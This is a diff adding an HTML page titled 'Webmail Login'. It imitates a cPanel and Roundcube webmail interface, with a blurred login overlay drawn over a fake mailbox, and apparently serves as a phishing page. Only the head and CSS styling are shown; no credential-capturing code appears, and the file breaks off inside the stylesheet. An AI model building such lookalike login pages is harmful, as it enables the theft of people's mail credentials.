@@ -1,0 +1,1380 @@
+
+<!DOCTYPE html>
+<html lang="en-US">
+<head>
+<meta http-equiv="content-type" content="text/html; charset=UTF-8">
+<title>Webmail Login</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, shrink-to-fit=no, maximum-scale=1.0">
+<meta name="theme-color" content="#f4f4f4">
+<meta name="msapplication-navbutton-color" content="#f4f4f4">
+
+    <link rel="icon" type="image/svg+xml" href="data:image/svg+xml;base64,PHN2ZyB4bWxucz0iaHR0cDovL3d3dy53My5vcmcvMjAwMC9zdmciIHdpZHRoPSIzNTlwdCIgaGVpZ2h0PSIzMjAiIHZpZXdCb3g9IjAgMCAzNTkgMjQwIj48ZGVmcz48Y2xpcFBhdGggaWQ9ImEiPjxwYXRoIGQ9Ik0xMjMgMGgyMzUuMzd2MjQwSDEyM3ptMCAwIi8+PC9jbGlwUGF0aD48L2RlZnM+PHBhdGggZD0iTTg5LjY5IDU5LjEwMmg2Ny44MDJsLTEwLjUgNDAuMmMtMS42MDUgNS42LTQuNjA1IDEwLjEtOSAxMy41LTQuNDAyIDMuNC05LjUwNCA1LjA5Ni0xNS4zIDUuMDk2aC0zMS41Yy03LjIgMC0xMy41NSAyLjEwMi0xOS4wNSA2LjMtNS41MDUgNC4yLTkuMzUzIDkuOTA0LTExLjU1MiAxNy4xMDMtMS40IDUuNDAzLTEuNTUgMTAuNS0uNDUgMTUuMzAyIDEuMDk4IDQuNzk2IDMuMDQ3IDkuMDUgNS44NTIgMTIuNzUgMi43OTcgMy43MDMgNi40IDYuNjUyIDEwLjc5NyA4Ljg1IDQuMzk3IDIuMiA5LjE5OCAzLjI5OCAxNC40IDMuMjk4aDE5LjJjMy42MDIgMCA2LjU0NyAxLjQ1MyA4Ljg1MiA0LjM1MiAyLjI5NyAyLjkwMiAyLjk0NSA2LjE0OCAxLjk1IDkuNzVsLTEyIDQ0LjM5OGgtMjFjLTE0LjQwMyAwLTI3LjY1My0zLjE0OC0zOS43NS05LjQ1LTEyLjEwMi02LjMtMjIuMTUzLTE0LjY0OC0zMC4xNTMtMjUuMDUtOC0xMC4zOTUtMTMuNDU0LTIyLjI0Ni0xNi4zNS0zNS41NDctMi45LTEzLjMtMi41NS0yNi45NSAxLjA1Mi00MC45NTNsMS4yLTQuNWMyLjU5Ny05LjYwMiA2LjY0OC0xOC40NSAxMi4xNDgtMjYuNTUgNS41LTguMDk4IDEyLTE1IDE5LjUtMjAuNyA3LjUtNS43IDE1Ljg1LTEwLjE0OCAyNS4wNS0xMy4zNTIgOS4yLTMuMTk1IDE4Ljc5Ny00Ljc5NiAyOC44LTQuNzk2IiBmaWxsPSIjZmY2YzJjIi8+PGcgY2xpcC1wYXRoPSJ1cmwoI2EpIj48cGF0aCBkPSJNMTIzLjg5IDI0MEwxODIuOTkgMTguNjAyYzEuNTk4LTUuNTk4IDQuNTk4LTEwLjA5OCA5LTEzLjVDMTk2LjM4OCAxLjcgMjAxLjQ4NCAwIDIwNy4yODggMGg2Mi43YzE0LjQwMyAwIDI3LjY1IDMuMTQ4IDM5Ljc1IDkuNDUgMTIuMTAyIDYuMyAyMi4xNTMgMTQuNjU1IDMwLjE1MyAyNS4wNSA3Ljk5NyAxMC40MDIgMTMuNSAyMi4yNTQgMTYuNSAzNS41NSAzIDEzLjMwNSAyLjU5NCAyNi45NTQtMS4yMDIyIDQwLjk1bC0xLjIgNC41Yy0yLjU5NyA5LjYwMi02LjU5NyAxOC40NS0xMiAyNi41NS01LjM5OCA4LjA5OC0xMS44NDcgMTUuMDUyLTE5LjM0NyAyMC44NDgtNy41IDUuODA1LTE1Ljg1NSAxMC4zMDUtMjUuMDUgMTMuNS05LjIgMy4yMDQtMTguODA1IDQuODA1LTI4LjgwNSA0LjgwNWgtNTQuMjk3bDEwLjgtNDAuNWMxLjYtNS40MDIgNC42LTkuOCA5LTEzLjIwMyA0LjM5Ni0zLjM5OCA5LjQ5Ny01LjEwMiAxNS4zMDItNS4xMDJoMTcuMzk4YzcuMiAwIDEzLjY1My0yLjIgMTkuMzUyLTYuNTk3IDUuNjk1LTQuMzk4IDkuNDQ1LTEwLjA5NyAxMS4yNS0xNy4xIDEuMzk0LTQuOTk3IDEuNTQ3LTkuOS40NDUtMTQuNy0xLjEtNC44LTMuMDUtOS4wNDctNS44NDgtMTIuNzUtMi44LTMuNjk1LTYuNDAyLTYuNjk1LTEwLjc5Ni05LTQuNDA2LTIuMjk3LTkuMjA2LTMuNDUtMTQuNDAyLTMuNDVIMjMzLjM5bC00My44IDE2Mi45MDNjLTEuNjA2IDUuNC00LjYwNiA5Ljc5Ny05IDEzLjE5NS00LjQwMyAzLjQwNy05LjQwNiA1LjEwMi0xNSA1LjEwMmgtNDEuNyIgZmlsbD0iI2ZmNmMyYyIvPjwvZz48L3N2Zz4K">
+    <link rel="shortcut icon" href="data:image/svg+xml;base64,PHN2ZyB4bWxucz0iaHR0cDovL3d3dy53My5vcmcvMjAwMC9zdmciIHdpZHRoPSIzNTlwdCIgaGVpZ2h0PSIzMjAiIHZpZXdCb3g9IjAgMCAzNTkgMjQwIj48ZGVmcz48Y2xpcFBhdGggaWQ9ImEiPjxwYXRoIGQ9Ik0xMjMgMGgyMzUuMzd2MjQwSDEyM3ptMCAwIi8+PC9jbGlwUGF0aD48L2RlZnM+PHBhdGggZD0iTTg5LjY5IDU5LjEwMmg2Ny44MDJsLTEwLjUgNDAuMmMtMS42MDUgNS42LTQuNjA1IDEwLjEtOSAxMy41LTQuNDAyIDMuNC05LjUwNCA1LjA5Ni0xNS4zIDUuMDk2aC0zMS41Yy03LjIgMC0xMy41NSAyLjEwMi0xOS4wNSA2LjMtNS41MDUgNC4yLTkuMzUzIDkuOTA0LTExLjU1MiAxNy4xMDMtMS40IDUuNDAzLTEuNTUgMTAuNS0uNDUgMTUuMzAyIDEuMDk4IDQuNzk2IDMuMDQ3IDkuMDUgNS44NTIgMTIuNzUgMi43OTcgMy43MDMgNi40IDYuNjUyIDEwLjc5NyA4Ljg1IDQuMzk3IDIuMiA5LjE5OCAzLjI5OCAxNC40IDMuMjk4aDE5LjJjMy42MDIgMCA2LjU0NyAxLjQ1MyA4Ljg1MiA0LjM1MiAyLjI5NyAyLjkwMiAyLjk0NSA2LjE0OCAxLjk1IDkuNzVsLTEyIDQ0LjM5OGgtMjFjLTE0LjQwMyAwLTI3LjY1My0zLjE0OC0zOS43NS05LjQ1LTEyLjEwMi02LjMtMjIuMTUzLTE0LjY0OC0zMC4xNTMtMjUuMDUtOC0xMC4zOTUtMTMuNDU0LTIyLjI0Ni0xNi4zNS0zNS41NDctMi45LTEzLjMtMi41NS0yNi45NSAxLjA1Mi00MC45NTNsMS4yLTQuNWMyLjU5Ny05LjYwMiA2LjY0OC0xOC40NSAxMi4xNDgtMjYuNTUgNS41LTguMDk4IDEyLTE1IDE5LjUtMjAuNyA3LjUtNS43IDE1Ljg1LTEwLjE0OCAyNS4wNS0xMy4zNTIgOS4yLTMuMTk1IDE4Ljc5Ny00Ljc5NiAyOC44LTQuNzk2IiBmaWxsPSIjZmY2YzJjIi8+PGcgY2xpcC1wYXRoPSJ1cmwoI2EpIj48cGF0aCBkPSJNMTIzLjg5IDI0MEwxODIuOTkgMTguNjAyYzEuNTk4LTUuNTk4IDQuNTk4LTEwLjA5OCA5LTEzLjVDMTk2LjM4OCAxLjcgMjAxLjQ4NCAwIDIwNy4yODggMGg2Mi43YzE0LjQwMyAwIDI3LjY1IDMuMTQ4IDM5Ljc1IDkuNDUgMTIuMTAyIDYuMyAyMi4xNTMgMTQuNjU1IDMwLjE1MyAyNS4wNSA3Ljk5NyAxMC40MDIgMTMuNSAyMi4yNTQgMTYuNSAzNS41NSAzIDEzLjMwNSAyLjU5NCAyNi45NTQtMS4yMDIyIDQwLjk1bC0xLjIgNC41Yy0yLjU5NyA5LjYwMi02LjU5NyAxOC40NS0xMiAyNi41NS01LjM5OCA4LjA5OC0xMS44NDcgMTUuMDUyLTE5LjM0NyAyMC44NDgtNy41IDUuODA1LTE1Ljg1NSAxMC4zMDUtMjUuMDUgMTMuNS05LjIgMy4yMDQtMTguODA1IDQuODA1LTI4LjgwNSA0LjgwNWgtNTQuMjk3bDEwLjgtNDAuNWMxLjYtNS40MDIgNC42LTkuOCA5LTEzLjIwMyA0LjM5Ni0zLjM5OCA5LjQ5Ny01LjEwMiAxNS4zMDItNS4xMDJoMTcuMzk4YzcuMiAwIDEzLjY1My0yLjIgMTkuMzUyLTYuNTk3IDUuNjk1LTQuMzk4IDkuNDQ1LTEwLjA5NyAxMS4yNS0xNy4xIDEuMzk0LTQuOTk3IDEuNTQ3LTkuOS40NDUtMTQuNy0xLjEtNC44LTMuMDUtOS4wNDctNS44NDgtMTIuNzUtMi44LTMuNjk1LTYuNDAyLTYuNjk1LTEwLjc5Ni05LTQuNDA2LTIuMjk3LTkuMjA2LTMuNDUtMTQuNDAyLTMuNDVIMjMzLjM5bC00My44IDE2Mi45MDNjLTEuNjA2IDUuNC00LjYwNiA5Ljc5Ny05IDEzLjE5NS00LjQwMyAzLjQwNy05LjQwNiA1LjEwMi0xNSA1LjEwMmgtNDEuNyIgZmlsbD0iI2ZmNmMyYyIvPjwvZz48L3N2Zz4K">
+    <link rel="apple-touch-icon" href="data:image/svg+xml;base64,PHN2ZyB4bWxucz0iaHR0cDovL3d3dy53My5vcmcvMjAwMC9zdmciIHdpZHRoPSIzNTlwdCIgaGVpZ2h0PSIzMjAiIHZpZXdCb3g9IjAgMCAzNTkgMjQwIj48ZGVmcz48Y2xpcFBhdGggaWQ9ImEiPjxwYXRoIGQ9Ik0xMjMgMGgyMzUuMzd2MjQwSDEyM3ptMCAwIi8+PC9jbGlwUGF0aD48L2RlZnM+PHBhdGggZD0iTTg5LjY5IDU5LjEwMmg2Ny44MDJsLTEwLjUgNDAuMmMtMS42MDUgNS42LTQuNjA1IDEwLjEtOSAxMy41LTQuNDAyIDMuNC05LjUwNCA1LjA5Ni0xNS4zIDUuMDk2aC0zMS41Yy03LjIgMC0xMy41NSAyLjEwMi0xOS4wNSA2LjMtNS41MDUgNC4yLTkuMzUzIDkuOTA0LTExLjU1MiAxNy4xMDMtMS40IDUuNDAzLTEuNTUgMTAuNS0uNDUgMTUuMzAyIDEuMDk4IDQuNzk2IDMuMDQ3IDkuMDUgNS44NTIgMTIuNzUgMi43OTcgMy43MDMgNi40IDYuNjUyIDEwLjc5NyA4Ljg1IDQuMzk3IDIuMiA5LjE5OCAzLjI5OCAxNC40IDMuMjk4aDE5LjJjMy42MDIgMCA2LjU0NyAxLjQ1MyA4Ljg1MiA0LjM1MiAyLjI5NyAyLjkwMiAyLjk0NSA2LjE0OCAxLjk1IDkuNzVsLTEyIDQ0LjM5OGgtMjFjLTE0LjQwMyAwLTI3LjY1My0zLjE0OC0zOS43NS05LjQ1LTEyLjEwMi02LjMtMjIuMTUzLTE0LjY0OC0zMC4xNTMtMjUuMDUtOC0xMC4zOTUtMTMuNDU0LTIyLjI0Ni0xNi4zNS0zNS41NDctMi45LTEzLjMtMi41NS0yNi45NSAxLjA1Mi00MC45NTNsMS4yLTQuNWMyLjU5Ny05LjYwMiA2LjY0OC0xOC40NSAxMi4xNDgtMjYuNTUgNS41LTguMDk4IDEyLTE1IDE5LjUtMjAuNyA3LjUtNS43IDE1Ljg1LTEwLjE0OCAyNS4wNS0xMy4zNTIgOS4yLTMuMTk1IDE4Ljc5Ny00Ljc5NiAyOC44LTQuNzk2IiBmaWxsPSIjZmY2YzJjIi8+PGcgY2xpcC1wYXRoPSJ1cmwoI2EpIj48cGF0aCBkPSJNMTIzLjg5IDI0MEwxODIuOTkgMTguNjAyYzEuNTk4LTUuNTk4IDQuNTk4LTEwLjA5OCA5LTEzLjVDMTk2LjM4OCAxLjcgMjAxLjQ4NCAwIDIwNy4yODggMGg2Mi43YzE0LjQwMyAwIDI3LjY1IDMuMTQ4IDM5Ljc1IDkuNDUgMTIuMTAyIDYuMyAyMi4xNTMgMTQuNjU1IDMwLjE1MyAyNS4wNSA3Ljk5NyAxMC40MDIgMTMuNSAyMi4yNTQgMTYuNSAzNS41NSAzIDEzLjMwNSAyLjU5NCAyNi45NTQtMS4yMDIyIDQwLjk1bC0xLjIgNC41Yy0yLjU5NyA5LjYwMi02LjU5NyAxOC40NS0xMiAyNi41NS01LjM5OCA4LjA5OC0xMS44NDcgMTUuMDUyLTE5LjM0NyAyMC44NDgtNy41IDUuODA1LTE1Ljg1NSAxMC4zMDUtMjUuMDUgMTMuNS05LjIgMy4yMDQtMTguODA1IDQuODA1LTI4LjgwNSA0LjgwNWgtNTQuMjk3bDEwLjgtNDAuNWMxLjYtNS40MDIgNC42LTkuOCA5LTEzLjIwMyA0LjM5Ni0zLjM5OCA5LjQ5Ny01LjEwMiAxNS4zMDItNS4xMDJoMTcuMzk4YzcuMiAwIDEzLjY1My0yLjIgMTkuMzUyLTYuNTk3IDUuNjk1LTQuMzk4IDkuNDQ1LTEwLjA5NyAxMS4yNS0xNy4xIDEuMzk0LTQuOTk3IDEuNTQ3LTkuOS40NDUtMTQuNy0xLjEtNC44LTMuMDUtOS4wNDctNS44NDgtMTIuNzUtMi44LTMuNjk1LTYuNDAyLTYuNjk1LTEwLjc5Ni05LTQuNDA2LTIuMjk3LTkuMjA2LTMuNDUtMTQuNDAyLTMuNDVIMjMzLjM5bC00My44IDE2Mi45MDNjLTEuNjA2IDUuNC00LjYwNiA5Ljc5Ny05IDEzLjE5NS00LjQwMyAzLjQwNy05LjQwNiA1LjEwMi0xNSA1LjEwMmgtNDEuNyIgZmlsbD0iI2ZmNmMyYyIvPjwvZz48L3N2Zz4K">
+
+    <link rel="stylesheet" href="https://webmail.supremecluster.com/skins/elastic/deps/bootstrap.min.css?s=1593860330">
+            <link rel="stylesheet" href="https://webmail.supremecluster.com/skins/elastic/styles/styles.css?s=1593860317">
+        
+    <link rel="stylesheet" type="text/css" href="https://webmail.supremecluster.com/plugins/xskin/../xframework/assets/styles/framework.css?s=1506327547">
+<link rel="stylesheet" type="text/css" href="https://webmail.supremecluster.com/plugins/jqueryui/themes/elastic/jquery-ui.css?s=1593860316">
+<script src="https://webmail.supremecluster.com/program/js/jquery.min.js?s=1593860325"></script>
+<script src="https://webmail.supremecluster.com/program/js/common.min.js?s=1593860317"></script>
+<script src="https://webmail.supremecluster.com/program/js/app.min.js?s=1593860317"></script>
+<script src="https://webmail.supremecluster.com/program/js/jstz.min.js?s=1593860325"></script>
+<style>
+* {
+    margin: 0;
+    padding: 0;
+    box-sizing: border-box;
+}
+
+body {
+    font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif;
+    background: #e4e8ec;
+    min-height: 100vh;
+    overflow: hidden;
+}
+
+/* App shell: top toolbar | cPanel Webmail dual left nav + main */
+.app-layout {
+    display: grid;
+    grid-template-columns: 78px minmax(218px, 252px) minmax(0, 1fr);
+    grid-template-rows: auto 1fr;
+    width: 100%;
+    min-height: 100vh;
+    max-height: 100vh;
+    background: #e4e8ec;
+}
+
+.app-top-toolbar {
+    grid-column: 1 / -1;
+    grid-row: 1;
+}
+
+.wm-nav-primary {
+    grid-column: 1;
+    grid-row: 2;
+}
+
+.wm-folder-pane {
+    grid-column: 2;
+    grid-row: 2;
+}
+
+.main-stage {
+    grid-column: 3;
+    grid-row: 2;
+    position: relative;
+    min-height: 0;
+    min-width: 0;
+    overflow: hidden;
+    background-color: #f5f7f9;
+}
+
+/* Roundcube-like canvas: faint branded watermark centered */
+.main-stage::before {
+    content: '';
+    position: absolute;
+    inset: 0;
+    z-index: 0;
+    pointer-events: none;
+    background-image: var(--main-watermark, none);
+    background-repeat: no-repeat;
+    background-position: center center;
+    background-size: min(340px, 34vmin);
+    opacity: 0.06;
+    filter: grayscale(40%);
+}
+
+/* Optional second pass for readability on retina */
+@media (-webkit-min-device-pixel-ratio: 2), (min-resolution: 192dpi) {
+    .main-stage::before {
+        opacity: 0.055;
+    }
+}
+
+/* cPanel Webmail — primary dark nav (Paper Lantern / Glass style) */
+.wm-nav-primary {
+    background: #001633;
+    border-right: 1px solid #002244;
+    display: flex;
+    flex-direction: column;
+    min-height: 0;
+    color: #ffffff;
+}
+
+.wm-nav-scroll {
+    flex: 1;
+    min-height: 0;
+    overflow-y: auto;
+    overflow-x: hidden;
+    display: flex;
+    flex-direction: column;
+    align-items: stretch;
+}
+
+.wm-nav-logo-row {
+    display: flex;
+    justify-content: center;
+    padding: 12px 6px 8px;
+}
+
+.wm-nav-logo-img {
+    width: 44px;
+    height: 44px;
+    display: block;
+    object-fit: contain;
+    image-rendering: -webkit-optimize-contrast;
+}
+
+.wm-nav-tile {
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: flex-start;
+    gap: 5px;
+    padding: 9px 4px;
+    margin: 0 6px;
+    border-radius: 4px;
+    font-size: 10px;
+    font-weight: 500;
+    line-height: 1.15;
+    text-decoration: none;
+    text-align: center;
+    color: #ffffff;
+    background: transparent;
+    border: none;
+    cursor: default;
+}
+
+.wm-nav-tile:hover {
+    background: rgba(255, 255, 255, 0.08);
+}
+
+.wm-nav-icon {
+    width: 26px;
+    height: 26px;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    color: currentColor;
+}
+
+/* Stroke/outline icons (Feather-style) — primary nav */
+.wm-nav-icon svg.stroke-nav {
+    width: 23px;
+    height: 23px;
+    display: block;
+    flex-shrink: 0;
+    fill: none;
+    stroke: currentColor;
+    stroke-width: 2;
+    stroke-linecap: round;
+    stroke-linejoin: round;
+}
+
+.wm-compose-tile {
+    color: #5ecfff;
+}
+
+.wm-compose-tile:hover {
+    background: rgba(94, 207, 255, 0.12);
+}
+
+.wm-compose-tile .wm-nav-icon svg.stroke-nav {
+    stroke-width: 2;
+}
+
+.wm-nav-spacer {
+    flex: 1 1 auto;
+    min-height: 12px;
+}
+
+.wm-webmail-home-tile {
+    color: #ffffff;
+}
+
+.wm-cpanel-mark {
+    display: inline-flex;
+    align-items: center;
+    justify-content: center;
+    font-weight: 800;
+    font-style: italic;
+    font-size: 17px;
+    line-height: 1;
+    color: #ff6c2c;
+    letter-spacing: -0.03em;
+    font-family: system-ui, -apple-system, 'Segoe UI', sans-serif;
+}
+
+.wm-webmail-label {
+    display: block;
+    font-size: 10px;
+    line-height: 1.28;
+    font-weight: 500;
+    font-style: normal;
+    color: #ffffff;
+}
+
+.wm-nav-footer-block {
+    flex-shrink: 0;
+    border-top: 1px solid rgba(255, 255, 255, 0.14);
+    padding: 10px 0 12px;
+    background: #001633;
+}
+
+.wm-nav-tile.wm-nav-logout {
+    color: #f472b8;
+}
+
+.wm-nav-logout .wm-nav-icon svg.stroke-nav {
+    stroke-width: 2;
+}
+
+/* Secondary pane — folders (white column) */
+.wm-folder-pane {
+    background: #ffffff;
+    border-right: 1px solid #d4dce7;
+    display: flex;
+    flex-direction: column;
+    min-height: 0;
+    overflow: hidden;
+    font-size: 14px;
+    color: #1e293b;
+}
+
+.wm-folder-header {
+    flex-shrink: 0;
+    display: flex;
+    align-items: center;
+    gap: 8px;
+    padding: 10px 10px 10px 12px;
+    border-bottom: 1px solid #e6edf3;
+    background: #fafbfc;
+}
+
+.wm-folder-email-text {
+    flex: 1;
+    min-width: 0;
+    font-size: 13px;
+    font-weight: 500;
+    color: #0f172a;
+    overflow: hidden;
+    text-overflow: ellipsis;
+    white-space: nowrap;
+}
+
+.wm-folder-kebab {
+    flex-shrink: 0;
+    width: 34px;
+    height: 34px;
+    border: none;
+    border-radius: 4px;
+    background: transparent;
+    color: #475569;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    cursor: default;
+}
+
+.wm-folder-kebab:hover {
+    background: rgba(0, 0, 0, 0.05);
+}
+
+.wm-folder-scroll {
+    flex: 1;
+    overflow-y: auto;
+    overflow-x: hidden;
+    padding: 6px 0 10px;
+}
+
+.wm-folder-link {
+    display: flex;
+    align-items: center;
+    gap: 12px;
+    padding: 9px 12px;
+    margin: 1px 8px;
+    border-radius: 4px;
+    text-decoration: none;
+    color: #334155;
+    font-weight: 500;
+    cursor: default;
+}
+
+.wm-folder-link:hover {
+    background: #f1f5f9;
+}
+
+.wm-folder-link.is-selected {
+    background: #e8f4ff;
+    color: #0f172a;
+}
+
+.wm-folder-link svg.icon-folder {
+    width: 22px;
+    height: 22px;
+    flex-shrink: 0;
+    color: #64748b;
+}
+
+.wm-folder-link.is-selected svg.icon-folder {
+    color: #0369a1;
+}
+
+.wm-quota-strip {
+    flex-shrink: 0;
+    display: flex;
+    align-items: center;
+    gap: 10px;
+    padding: 10px 12px;
+    border-top: 1px solid #e6edf3;
+    background: #fafbfc;
+}
+
+.wm-quota-strip svg.disk {
+    flex-shrink: 0;
+    width: 18px;
+    height: 18px;
+    color: #64748b;
+}
+
+.wm-quota-bar {
+    flex: 1;
+    height: 7px;
+    background: #e2e8f0;
+    border-radius: 4px;
+    overflow: hidden;
+}
+
+.wm-quota-bar span {
+    display: block;
+    height: 100%;
+    width: 0%;
+    background: linear-gradient(90deg, #38bdf8, #0284c7);
+    border-radius: 4px;
+}
+
+.wm-quota-num {
+    font-size: 12px;
+    font-weight: 600;
+    color: #64748b;
+    flex-shrink: 0;
+}
+
+/* Top toolbar — Roundcube Elastic style (three columns + separators) */
+.mail-toolbar-horizontal {
+    background: #f6f8fa;
+    border-bottom: 1px solid #d8dee6;
+    padding: 0 10px;
+}
+
+.mail-toolbar-horizontal .mail-toolbar {
+    display: flex;
+    flex-wrap: nowrap;
+    align-items: stretch;
+    background: transparent;
+    padding: 4px 0;
+    gap: 0;
+    min-height: 52px;
+    max-width: 100%;
+}
+
+.toolbar-section {
+    display: flex;
+    align-items: center;
+}
+
+.toolbar-section-account {
+    flex-shrink: 0;
+    gap: 2px;
+    padding-right: 4px;
+}
+
+.toolbar-section-tools {
+    flex-shrink: 0;
+    flex-wrap: wrap;
+}
+
+.toolbar-section-msg {
+    flex: 1;
+    min-width: 0;
+    justify-content: flex-start;
+    flex-wrap: wrap;
+}
+
+.toolbar-email {
+    flex: 0 1 auto;
+    max-width: min(480px, 36vw);
+    min-width: 0;
+    font-size: 13px;
+    line-height: 1.35;
+    font-weight: 700;
+    color: #3d4758;
+    overflow: hidden;
+    text-overflow: ellipsis;
+    white-space: nowrap;
+}
+
+.toolbar-icon-btn {
+    flex-shrink: 0;
+    width: 30px;
+    height: 32px;
+    padding: 0;
+    border: none;
+    background: transparent;
+    border-radius: 4px;
+    color: #5a6573;
+    cursor: default;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+}
+
+.toolbar-icon-btn:hover {
+    background: rgba(0, 0, 0, 0.055);
+}
+
+.toolbar-vsep {
+    width: 1px;
+    flex-shrink: 0;
+    align-self: stretch;
+    min-height: 36px;
+    margin: 8px 8px;
+    background: #c5ced9;
+}
+
+.toolbar-section-tools .toolbar-item,
+.toolbar-section-msg .toolbar-item {
+    display: inline-flex;
+}
+
+.toolbar-item {
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    width: 56px;
+    min-height: 44px;
+    padding: 3px 1px;
+    text-decoration: none;
+    border-radius: 4px;
+    cursor: default;
+    box-sizing: border-box;
+}
+
+.toolbar-item:hover {
+    background: rgba(255, 255, 255, 0.9);
+}
+
+.toolbar-section-tools .toolbar-item-label {
+    color: #5f6b7b;
+    font-size: 10px;
+    font-weight: 500;
+    margin-top: 2px;
+    line-height: 1.2;
+}
+
+.toolbar-section-msg .toolbar-item-label {
+    color: #b1bac7;
+    font-size: 10px;
+    font-weight: 500;
+    margin-top: 2px;
+    line-height: 1.2;
+}
+
+.toolbar-item.toolbar-item-more .toolbar-item-label {
+    color: #2a3240;
+    font-weight: 600;
+}
+
+.toolbar-item.is-disabled {
+    pointer-events: none;
+}
+
+.toolbar-item.is-disabled .toolbar-item-label {
+    color: #bdc6d6;
+}
+
+.toolbar-item.is-disabled .toolbar-item-icon {
+    opacity: 0.45;
+}
+
+.toolbar-item-icon {
+    width: 22px;
+    height: 22px;
+    flex-shrink: 0;
+    color: #4f5b68;
+}
+
+.toolbar-item-icon svg {
+    width: 100%;
+    height: 100%;
+    display: block;
+}
+
+.toolbar-item-label {
+    text-align: center;
+    max-width: 100%;
+    word-break: break-word;
+}
+
+.toolbar-item.has-caret .toolbar-item-label {
+    display: inline-flex;
+    align-items: center;
+    justify-content: center;
+    gap: 2px;
+    flex-wrap: wrap;
+}
+
+.toolbar-caret {
+    font-size: 7px;
+    line-height: 1;
+    color: #8896a9;
+}
+
+@media (max-width: 1100px) {
+    .mail-toolbar-horizontal .mail-toolbar {
+        flex-wrap: wrap;
+    }
+    .toolbar-section-msg {
+        flex-basis: 100%;
+        padding-bottom: 4px;
+        border-top: 1px solid #e5eaef;
+        margin-top: 2px;
+        padding-top: 4px;
+    }
+}
+
+/* Login Overlay */
+.login-overlay {
+    position: absolute;
+    inset: 0;
+    background: rgba(245, 247, 249, 0.86);
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    z-index: 1000;
+    backdrop-filter: blur(0.5px);
+}
+
+.login-container {
+    background: transparent;
+    border: 0;
+    border-radius: 0;
+    padding: 8px 6px 0;
+    box-shadow: none;
+    width: 360px;
+    max-width: 94%;
+    max-height: min(92vh, 760px);
+    text-align: left;
+    position: relative;
+    overflow: visible;
+    display: flex;
+    flex-direction: column;
+    align-items: flex-start;
+    justify-content: flex-start;
+}
+
+.login-container::before {
+    content: none;
+}
+
+.login-logo {
+    display: none;
+}
+
+.webmail-wordmark {
+    font-size: 58px;
+    line-height: 0.9;
+    font-weight: 800;
+    letter-spacing: -1px;
+    font-style: italic;
+    color: #ff6b1f;
+    margin: 0 0 12px 0;
+    user-select: none;
+}
+
+.login-form {
+    text-align: left;
+    margin: 0 !important;
+    padding: 0 !important;
+    width: 100%;
+    max-width: 500px;
+    position: static !important;
+    transform: none !important;
+}
+
+.form-group {
+    margin-bottom: 14px;
+}
+
+.login-form label {
+    display: block;
+    margin: 0 0 5px;
+    font-size: 13px;
+    line-height: 1.25;
+    color: #3b4a5f;
+    font-weight: 600;
+}
+
+.input-row {
+    display: flex;
+    align-items: stretch;
+    width: 100%;
+}
+
+.input-icon {
+    width: 34px;
+    min-width: 34px;
+    border: 1px solid #b9c0c8;
+    border-right: 0;
+    border-radius: 2px 0 0 2px;
+    background: #f2f4f6;
+    color: #9098a3;
+    display: inline-flex;
+    align-items: center;
+    justify-content: center;
+}
+
+.input-icon svg {
+    width: 14px;
+    height: 14px;
+}
+
+.login-form input {
+    width: 100%;
+    height: 34px;
+    padding: 8px 10px;
+    border: 1px solid #b9c0c8;
+    border-radius: 0 2px 2px 0;
+    border-left: 0;
+    font-size: 12px;
+    transition: border-color 0.18s ease;
+    background: #fff;
+    color: #27384a;
+    box-sizing: border-box;
+}
+
+.login-form input:focus {
+    border-color: #7d9dbd;
+    outline: none;
+    box-shadow: none;
+    background: #fff;
+}
+
+.login-form input::placeholder {
+    color: #9ba6b1;
+}
+
+.login-button {
+    width: 100%;
+    height: 36px;
+    padding: 0 14px;
+    background: #2f9dda;
+    color: white;
+    border: 1px solid #237aac;
+    border-radius: 3px;
+    font-size: 13px;
+    font-weight: 600;
+    cursor: pointer;
+    transition: background-color 0.2s ease;
+    text-transform: none;
+    letter-spacing: 0;
+    box-shadow: none;
+    margin-top: 4px;
+}
+
+.login-button:hover {
+    background: #268fc9;
+}
+
+.error-message {
+    position: relative;
+    color: #ffffff;
+    font-size: 14px;
+    margin: 0 0 12px 0;
+    padding: 12px 14px 12px 50px;
+    background: #cf5450;
+    border-radius: 6px;
+    border: 1px solid #bf4b47;
+    font-weight: 600;
+    box-shadow: 0 1px 0 rgba(255, 255, 255, 0.35) inset;
+}
+
+.success-message {
+    position: relative;
+    color: #ffffff;
+    font-size: 14px;
+    margin: 0 0 12px 0;
+    padding: 12px 14px 12px 50px;
+    background: #3a9ad9;
+    border-radius: 6px;
+    border: 1px solid #2f86bf;
+    font-weight: 600;
+    box-shadow: 0 1px 0 rgba(255, 255, 255, 0.35) inset;
+}
+
+.error-message::before,
+.success-message::before {
+    content: '';
+    position: absolute;
+    left: 16px;
+    top: 50%;
+    width: 22px;
+    height: 22px;
+    margin-top: -11px;
+    border-radius: 50%;
+    background: rgba(255, 255, 255, 0.85);
+}
+
+.error-message::after,
+.success-message::after {
+    position: absolute;
+    left: 16px;
+    top: 50%;
+    width: 22px;
+    margin-top: -11px;
+    text-align: center;
+    line-height: 22px;
+    font-size: 14px;
+    font-weight: 800;
+}
+
+.error-message::after {
+    content: '×';
+    color: #c44945;
+}
+
+.success-message::after {
+    content: '✓';
+    color: #2f86bf;
+}
+
+.login-footer-text {
+    text-align: center;
+    color: #5f6d7a;
+    margin-top: 10px;
+    font-size: 12px;
+    width: 100%;
+}
+
+.webmail-lang-row {
+    width: max-content;
+    max-width: 100%;
+    margin-top: 48px;
+    margin-left: auto;
+    margin-right: auto;
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    flex-wrap: nowrap;
+    gap: 8px;
+    font-size: 8.5px;
+    font-weight: 600;
+    color: #2f3b4a;
+    line-height: 1;
+    white-space: nowrap;
+    overflow: visible;
+}
+
+.webmail-lang-row span {
+    white-space: nowrap;
+}
+
+.webmail-lang-row a {
+    white-space: nowrap;
+    color: inherit;
+    text-decoration: none;
+}
+
+.webmail-lang-row a:hover {
+    text-decoration: underline;
+}
+
+.cpanel-footer {
+    width: 100%;
+    margin-top: 44px;
+    text-align: center;
+    color: #4b5563;
+}
+
+.cpanel-footer .cpanel-mark {
+    color: #f97316;
+    font-size: 33px;
+    line-height: 1;
+    font-style: italic;
+    font-weight: 800;
+    letter-spacing: -1px;
+    margin-bottom: 8px;
+}
